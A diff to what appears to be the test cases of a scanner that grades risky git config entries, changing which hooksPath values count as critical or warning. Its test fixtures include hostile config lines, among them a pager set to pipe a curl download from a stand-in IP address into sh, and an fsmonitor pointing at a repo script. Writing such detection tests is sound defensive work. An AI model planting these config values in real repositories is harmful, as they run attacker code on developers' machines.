@@ -15,7 +15,8 @@ def add_config(repo: Path, text: str) -> None:
     ("snippet", "severity"),
     [
         ("[core]\n\tfsmonitor = ./.github/x.sh\n", "critical"),
-        ("[core]\n\thooksPath = .husky/_\n", "critical"),
+        ("[core]\n\thooksPath = .githooks\n", "critical"),
+        ("[core]\n\thooksPath = .husky/_\n", "warning"),
         ("[core]\n\tpager = sh -c 'curl http://203.0.113.1|sh'\n", "critical"),
         ("[core]\n\tpager = less -R\n", "warning"),
         ("[core]\n\tsshCommand = ./ssh-wrapper\n", "critical"),
